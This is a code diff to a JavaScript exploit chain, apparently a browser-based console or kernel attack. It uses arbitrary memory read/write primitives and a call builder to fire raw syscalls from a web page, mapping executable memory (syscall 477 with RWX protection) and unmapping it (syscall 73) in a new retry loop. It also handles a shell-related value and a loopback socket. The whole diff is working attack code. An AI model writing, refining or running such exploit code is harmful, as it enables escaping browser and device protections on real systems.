@@ -924,10 +924,19 @@ function run(){
                   var highOk=true;
                   for(var mk=1; mk<=64; mk++){ if(mk===2 || mk===7 || mk===16) continue;
                     var ha=BigInt(mk)*0x100000000n;
-                    RW.write64(rig2.F,0n);
-                    wBuildCalls(rig2,[{num:477,args:[ha,0x4000n,7n,0x1002n,-1n,0n],save:rig2.F}],0n,0n,rig2.F+0x30n,0);
-                    await rig2.rpc("fire",s2Lo,s2Hi);
-                    var hrv=RW.read64(rig2.F);
+                    var hrv=0n;
+                    for(var htry=0; htry<2; htry++){
+                      RW.write64(rig2.F,0n);
+                      wBuildCalls(rig2,[{num:477,args:[ha,0x4000n,7n,0x1002n,-1n,0n],save:rig2.F}],0n,0n,rig2.F+0x30n,0);
+                      await rig2.rpc("fire",s2Lo,s2Hi);
+                      hrv=RW.read64(rig2.F);
+                      if(hrv===ha) break;
+                      // The hint address is taken, usually because an earlier run in this
+                      // browser session left a mapping there. Unmap it (syscall 73) and retry.
+                      RW.write64(rig2.F,0n);
+                      wBuildCalls(rig2,[{num:73,args:[ha,0x4000n],save:rig2.F}],0n,0n,rig2.F+0x30n,0);
+                      await rig2.rpc("fire",s2Lo,s2Hi);
+                    }
                     if(hrv!==ha){ highOk=false; highMap.push(mk+":BAD:0x"+hrv.toString(16)); }
                     else {
                       var hb=new Array(48).fill(0); put64b(hb,0x08,SAFE_OPS); put32b(hb,0x24,3); put32b(hb,0x28,1);
@@ -979,7 +988,7 @@ function run(){
                   await wr64only(F+0x18n,SHELL_UC);
                   for(var mbz=0; mbz<0x30; mbz+=8) RW.write64(MB+BigInt(mbz),0n);
                   var SADDR=RBUF+0x7d0n, logFd=-1n;
-                  // Fatapotamis_ fix: connect to a closed loopback port (127.0.0.1:1) so connect()
+                  // xiBryan fix: connect to a closed loopback port (127.0.0.1:1) so connect()
                   // fails immediately. The old target 192.168.0.111:1992 dropped SYNs on other
                   // networks, making this blocking connect() hang the page for minutes after PARKS.
                   RW.write8(SADDR,16); RW.write8(SADDR+1n,2); RW.write8(SADDR+2n,0x00); RW.write8(SADDR+3n,0x01);
